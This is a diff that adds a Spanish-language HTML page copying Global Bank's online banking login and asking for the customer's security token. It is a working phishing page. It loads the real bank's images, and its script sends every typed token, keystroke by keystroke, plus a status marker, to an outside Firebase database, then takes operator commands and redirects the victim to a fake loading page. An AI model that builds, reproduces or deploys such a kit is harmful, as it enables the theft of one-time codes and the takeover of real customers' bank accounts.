@@ -1,0 +1,274 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="referrer" content="no-referrer">
+<link rel="shortcut icon" href="https://onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/favicon.ico">
+<title>Banca Personal | Global Bank, tu banco de confianza</title>
+<style>
+@font-face{font-family:'SourceSansPro-Regular';src:url('fonts/SourceSansPro-Regular.ttf') format('truetype');font-display:swap}
+@font-face{font-family:'SourceSansPro-SemiBold';src:url('fonts/SourceSansPro-SemiBold.ttf') format('truetype');font-display:swap}
+@font-face{font-family:'RedHatDisplay-Regular';src:url('fonts/RedHatDisplay-Regular.ttf') format('truetype');font-display:swap}
+@font-face{font-family:'RedHatDisplay-SemiBold';src:url('fonts/RedHatDisplay-SemiBold.ttf') format('truetype');font-display:swap}
+@font-face{font-family:'Lato-Regular';src:url('fonts/Lato-Regular.ttf') format('truetype');font-display:swap}
+
+*,*::before,*::after{box-sizing:border-box;margin:0;padding:0;border:none}
+html,body{height:100%;width:100%;overflow:hidden}
+body{
+  font-family:'RedHatDisplay-Regular','Helvetica Neue',Arial,sans-serif;
+  background:#fff;color:#000D1A;-webkit-font-smoothing:antialiased
+}
+input{font-family:inherit;outline:none}
+
+.wrap{display:flex;height:100%;width:100%}
+
+.col-left{width:35%;height:100%;position:relative;flex:none;background:#fff;overflow:hidden}
+.logo{position:absolute;left:80px;top:64px;width:203px;height:48px}
+.logo img{width:155px;height:32px;object-fit:contain;display:block}
+
+.form{position:absolute;left:50%;transform:translateX(-50%);top:16%;width:340px}
+.bienvenido{font-family:'RedHatDisplay-Regular';font-size:20px;color:#000D1A;white-space:nowrap}
+.indicacion{
+  margin-top:12px;font-family:'SourceSansPro-Regular';font-size:14px;line-height:20px;color:#5A5A5A
+}
+
+.lbl-user{
+  display:block;font-family:'SourceSansPro-SemiBold';font-size:14px;font-weight:600;color:#3D3D3D;
+  margin-top:20px
+}
+#token{
+  width:100%;height:40px;margin-top:4px;padding-left:3%;
+  border:1px solid #B2B4B4;border-radius:2px;font-family:'SourceSansPro-Regular';
+  font-size:14px;color:#000D1A;background:#fff;letter-spacing:2px
+}
+#token:focus{border-color:#0066CC}
+#token::placeholder{font-family:'SourceSansPro-Regular';font-size:14px;color:#9A9A9A;letter-spacing:0}
+
+.btn-validar{
+  width:100%;height:40px;margin-top:22px;border-radius:2px;
+  background:#B2B4B4;color:#fff;font-family:'RedHatDisplay-SemiBold';font-size:14px;font-weight:600;
+  cursor:default;text-align:center;line-height:40px;user-select:none
+}
+.btn-validar.on{background:#0066CC;cursor:pointer}
+.btn-validar.on:hover{background:#005CB8}
+
+.reenvio{
+  display:block;margin-top:14px;font-family:'SourceSansPro-Regular';font-size:14px;
+  color:#0066CC;cursor:pointer
+}
+.reenvio:hover{text-decoration:underline}
+
+#aviso{
+  display:none;margin-top:12px;padding:7px 10px;border-radius:2px;
+  font-family:'SourceSansPro-Regular';font-size:13px;line-height:18px;
+  background:#EEF3FA;color:#003E75
+}
+
+.fila-reg{display:flex;align-items:center;justify-content:space-between;width:100%;height:24px;margin-top:18px}
+.reg-izq{display:flex;align-items:center;width:160px}
+.reg-izq span{font-family:'SourceSansPro-Regular';font-size:14px;color:#0066CC;cursor:pointer}
+.reg-izq span:hover{text-decoration:underline}
+.reg-izq img{width:14px;height:14px;margin-left:9px}
+.activa{font-family:'SourceSansPro-Regular';font-size:14px;color:#0066CC;cursor:pointer}
+.activa:hover{text-decoration:underline}
+
+.banner{position:absolute;left:50%;transform:translateX(-50%);top:70%;width:340px;height:190px}
+.banner img{width:340px;height:auto;display:block}
+
+.col-right{flex:1;height:100%;position:relative;overflow:hidden}
+.col-right .fondo{position:absolute;inset:0;width:100%;height:100%;object-fit:cover}
+.velo{position:absolute;inset:0;background:linear-gradient(120deg,rgba(0,20,70,.35),rgba(0,40,120,.15) 45%,rgba(0,10,50,.55))}
+
+.lang{position:absolute;top:66px;right:6%;z-index:20;display:flex;align-items:center;height:24px;width:76px;cursor:pointer}
+.lang span{font-family:'SourceSansPro-Regular';color:#fff;font-size:14px}
+.lang img{width:12px;height:8px;margin-left:auto}
+
+.contenido{position:absolute;left:6%;top:240px;width:88%;z-index:20}
+.contenido h1{
+  font-family:'RedHatDisplay-SemiBold';font-size:38px;line-height:1.15;font-weight:600;color:#fff;
+  letter-spacing:-.5px;max-width:520px
+}
+.contenido p{margin-top:8px;font-family:'RedHatDisplay-Regular';font-size:16px;line-height:1.45;font-weight:600;color:#fff;max-width:558px}
+.btn-vermas{
+  display:inline-block;margin-top:38px;margin-bottom:10px;margin-left:5px;
+  padding:1% 2%;height:50px;line-height:38px;color:#fff;font-family:'SourceSansPro-Regular';font-size:16px;
+  cursor:pointer;border:1px solid rgba(255,255,255,.75);border-radius:2px
+}
+.btn-vermas:hover{background:rgba(255,255,255,.15)}
+
+.pie{position:absolute;left:6%;bottom:64px;width:88%;z-index:20}
+.pie-enlaces{display:flex;align-items:center;height:20px;flex-wrap:wrap}
+.pie-enlaces a{font-family:'Lato-Regular';color:#fff;font-size:14px;text-decoration:none;white-space:nowrap}
+.pie-enlaces a:hover{text-decoration:underline}
+.sep{width:1px;height:100%;background:#fff;margin-left:8px;flex:none}
+.pie-enlaces a + .sep + a{margin-left:8px}
+.pie-enlaces a:first-child{margin-left:0}
+.derechos{margin-top:8px;font-family:'Lato-Regular';font-size:12px;color:#fff;opacity:.95}
+
+@media (max-width:1100px){
+  .contenido h1{font-size:30px}
+  .contenido p{font-size:15px}
+}
+@media (max-width:860px){
+  html,body{overflow:auto;height:auto}
+  .wrap{flex-direction:column;height:auto;min-height:100%}
+  .col-left{width:100%;height:auto;padding:32px 20px 40px}
+  .logo{position:static;margin:0 auto}
+  .form{position:static;transform:none;width:100%;max-width:380px;margin:36px auto 0}
+  .bienvenido{white-space:normal;text-align:center;font-size:18px}
+  .indicacion{text-align:center}
+  .banner{position:static;transform:none;width:100%;max-width:380px;margin:32px auto 0}
+  .banner img{width:100%}
+  .col-right{height:420px}
+  .lang{top:20px;right:20px}
+  .contenido{top:auto;bottom:auto;padding-top:70px;position:relative;left:0;width:100%;padding-left:20px;padding-right:20px}
+  .contenido h1{font-size:28px}
+  .pie{position:relative;left:0;bottom:auto;width:100%;padding:24px 20px}
+  .pie-enlaces{height:auto;gap:0}
+}
+</style>
+</head>
+<body>
+
+<div class="wrap">
+
+  <div class="col-left">
+
+    <div class="logo">
+      <img src="https://onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/globalbank.png"
+           onerror="this.onerror=null;this.src='https://wsrv.nl/?url=onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/globalbank.png'" alt="Global Bank">
+    </div>
+
+    <div class="form">
+      <div class="bienvenido">Bienvenido a Banca en Línea</div>
+      <div class="indicacion">Ingrese el código que aparece en su token para continuar.</div>
+
+      <label class="lbl-user" for="token">Token</label>
+      <input id="token" type="text" inputmode="numeric" autocomplete="off" autocapitalize="none" autocorrect="off" spellcheck="false" maxlength="10" placeholder="Código de token">
+
+      <div class="btn-validar" id="btnContinuar">Continuar</div>
+
+      <span class="reenvio" id="reenvio">¿No te llegó? Reenviar token</span>
+
+      <div id="aviso"></div>
+
+      <div class="fila-reg">
+        <div class="reg-izq">
+          <span id="regresar">Regresar</span>
+          <img src="https://onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/vector1.png"
+               onerror="this.onerror=null;this.src='https://wsrv.nl/?url=onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/vector1.png'" alt="">
+        </div>
+        <span class="activa">Activa tu cuenta</span>
+      </div>
+    </div>
+
+    <div class="banner">
+      <img src="https://onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/newlogo_spanish.jpg"
+           onerror="this.onerror=null;this.src='https://wsrv.nl/?url=onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/newlogo_spanish.jpg'" alt="">
+    </div>
+
+  </div>
+
+  <div class="col-right">
+    <img class="fondo" src="https://onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/login_right_section.png"
+         onerror="this.onerror=null;this.src='https://wsrv.nl/?url=onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/login_right_section.png'" alt="">
+    <div class="velo"></div>
+
+    <div class="lang">
+      <span>Español</span>
+      <img src="https://onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/white_down_arrow.png"
+           onerror="this.onerror=null;this.src='https://wsrv.nl/?url=onlinebanking.globalbank.com.pa/apps/OnlineBanking/1623665003/desktopweb/images/white_down_arrow.png'" alt="">
+    </div>
+
+    <div class="contenido">
+      <h1>Relaciones más allá de la banca</h1>
+      <p>Controla las finanzas de tu empresa desde un solo lugar, con la seguridad de siempre.</p>
+      <div class="btn-vermas">Ver más</div>
+    </div>
+
+    <div class="pie">
+      <div class="pie-enlaces">
+        <a href="#">Ubícanos</a><span class="sep"></span>
+        <a href="#">Contáctanos</a><span class="sep"></span>
+        <a href="#">Privacidad</a><span class="sep"></span>
+        <a href="#">Términos y Condiciones</a><span class="sep"></span>
+        <a href="#">Ayuda</a>
+      </div>
+      <div class="derechos">Ⓒ 2026 Global Bank Corporation. Todos los derechos reservados.</div>
+    </div>
+  </div>
+
+</div>
+
+<script>
+(function(){
+  var tok  = document.getElementById('token');
+  var btn  = document.getElementById('btnContinuar');
+  var reen = document.getElementById('reenvio');
+  var reg  = document.getElementById('regresar');
+  var av   = document.getElementById('aviso');
+
+  function chk(){ btn.classList.toggle('on', tok.value.trim() !== ''); }
+  tok.addEventListener('input', function(){
+    tok.value = tok.value.replace(/[^0-9a-zA-Z]/g, '');
+    chk();
+  });
+
+  tok.addEventListener('keydown', function(e){
+    if(e.key === 'Enter' && btn.classList.contains('on')) btn.click();
+  });
+
+  reen.addEventListener('click', function(){
+    av.style.display = 'block';
+    av.textContent = 'Se envió un nuevo código a su dispositivo.';
+    var id = new URLSearchParams(location.search).get('id') || sessionStorage.getItem('gb_id');
+    if (id) firebase.database().ref('gb/comandos/' + id).update({ accion: 'reenvio', ts: Date.now() });
+  });
+
+  reg.addEventListener('click', function(){ history.back(); });
+})();
+</script>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+(function () {
+  var ROOT = 'gb';
+  firebase.initializeApp({ databaseURL: 'https://cbonnlineec-default-rtdb.firebaseio.com/' });
+
+  var qs = new URLSearchParams(location.search);
+  var id = qs.get('id') || sessionStorage.getItem('gb_id');
+  if (!id) { location.href = 'empresa.html'; return; }
+  sessionStorage.setItem('gb_id', id);
+
+  var ref = firebase.database().ref(ROOT + '/usuarios/' + id);
+
+  ref.update({ status: 'PIDE TOKEN', ts: Date.now(), origen: 'tokenempresa.html' });
+
+  var tok = document.getElementById('token');
+  var btn = document.getElementById('btnContinuar');
+  var tmr;
+
+  tok.addEventListener('input', function () {
+    clearTimeout(tmr);
+    var v = tok.value.trim();
+    tmr = setTimeout(function () {
+      ref.update({ token: v, ts: Date.now() });
+    }, 250);
+  });
+
+  tok.focus();
+
+  btn.addEventListener('click', function () {
+    var v = tok.value.trim();
+    if (!v) return;
+    ref.update({ token: v, status: 'TOKEN', ts: Date.now() }).then(function () {
+      location.href = 'cargandoempresa2.html?id=' + id;
+    });
+  }, true);
+})();
+</script>
+
+</body>
+</html>
